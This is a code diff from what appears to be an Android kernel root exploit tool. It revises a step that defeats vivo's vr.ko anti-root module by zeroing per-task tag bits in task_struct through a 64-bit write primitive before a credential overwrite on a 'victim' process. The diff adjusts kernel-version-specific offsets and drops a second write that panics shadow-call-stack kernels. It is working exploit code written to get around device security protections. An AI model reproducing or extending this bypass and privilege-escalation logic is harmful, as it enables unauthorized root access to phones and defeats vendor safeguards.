@@ -20,7 +20,6 @@
 #include "kernel/target.h"
 #include "kernelsnitch/utils.h"
 #include "profile/accessors.hpp"
-#include "profile/macros.h"
 #include "race/threads.hpp"
 #include "route/route_api.hpp"
 #include "route/route_middleware.hpp"
@@ -1922,20 +1921,21 @@ namespace ghostlock::session::backend {
             /* ------------------------------------------------------------------
          * vivo vr.ko anti-root per-task bypass (ported from root.c)
          * ------------------------------------------------------------------
-         * Only the 6.x vr.ko generation uses the per-task tags: a byte at
-         * task+0x06 (inside thread_info.flags) and one at task+0x2c. The 5.10
-         * generation has neither, and on a 5.10 Image task+0x28 is
-         * thread_info.scs_sp, so zeroing the aligned word panics a
-         * CONFIG_SHADOW_CALL_STACK kernel.
+         * Only the 6.x vr.ko generation uses the per-task tags: tag A inside
+         * thread_info.flags (task+0x04 on 6.1, task+0x06 on 6.6/6.12) and tag
+         * B at task+0x2c (padding). The 5.10 generation has neither.
          *
-         * The UI choice is authoritative: Auto clears the tags only when the
-         * probe finds a vr module AND the profile is 6.x, On forces the writes
-         * (the 5.x direction is warned about and logged), Off never writes.
+         * The UI choice is authoritative: Auto clears only when the probe finds
+         * a vr module AND the profile is 6.x, On forces the write (the 5.x
+         * direction is warned about and logged), Off never writes.
          *
-         * This exploit primitive is 64-bit granular, so:
-         *   – task+0x00 (thread_info.flags) covers tag A at +0x06 and also
-         *     clears the syscall-tracepoint bit (0x400).
-         *   – tag B is at +0x2c; we align down to 0x28 and zero the word.
+         * This exploit primitive is 64-bit granular, so the clear is one
+         * 8-byte zero store at task+0x00 (thread_info.flags): it clears tag A
+         * and the syscall-tracepoint bit that gates the module's sys_exit kill
+         * handler. Tag B is deliberately left untouched: the aligned window
+         * covering it starts at task+0x28, which is thread_info.cpu on 6.x and
+         * thread_info.scs_sp on 5.10 (CONFIG_SHADOW_CALL_STACK=y); zeroing it
+         * clobbers a live field. See src/core/vrko/vrko_tag.h.
          * ------------------------------------------------------------------ */
             support::run_state::enter("w2b");
             {
@@ -1946,7 +1946,7 @@ namespace ghostlock::session::backend {
                     vr_probed = true;
                     pr_info("vr.ko probe: /proc/modules readable=%d name=%s\n",
                             vr.readable, vr.name[0] ? vr.name : "<none>");
-                    /* Before the tag writes: if the tag-B write is the thing that
+                    /* Before the flags-word clear: if the write is the thing that
                      * kills this device, the module copy is already in the run
                      * folder and the export carries it. */
                     if (vr.present) {
@@ -1979,12 +1979,11 @@ namespace ghostlock::session::backend {
                 }
 
                 if (vr_write_tags) {
-                    /* The two zero writes, in the shared order: the flags word
-                     * (tag A + tracepoint bit) first, then tag B's aligned
-                     * window. Fail closed: a partial clear is the (0,1) state
-                     * the module kills unconditionally at the next syscall
-                     * return, so the victim is retired here and W2 is never
-                     * attempted on it. */
+                    /* One zero write: the flags word (tag A + tracepoint bit).
+                     * Tag B is deliberately left untouched (its aligned window
+                     * is thread_info.cpu/scs_sp). Fail closed: if the write did
+                     * not land, the task may still be tagged, so the victim is
+                     * retired here and W2 is never attempted on it. */
                     vrko_targets vr_targets{};
                     vrko_plan(child_task, &vr_targets);
                     auto vr_write_zero = [](void *ctx, unsigned long long addr,
@@ -2003,11 +2002,8 @@ namespace ghostlock::session::backend {
                     if (vr_clear_status == VRKO_CLEAR_OK) {
                         pr_success("VR.ko per-task tags cleared\n");
                     } else {
-                        pr_warning("VR.ko tag clear failed (phase=%s); retiring the "
-                                   "victim, no credential write this round\n",
-                                   vr_clear_status == VRKO_CLEAR_FLAGS_FAILED
-                                           ? "flags"
-                                           : "tagB");
+                        pr_warning("VR.ko tag clear failed; retiring the "
+                                   "victim, no credential write this round\n");
                         write(pipes.cmd_write.get(), "X", 1);
                         pipes.cmd_write.reset();
                         pipes.uid_read.reset();
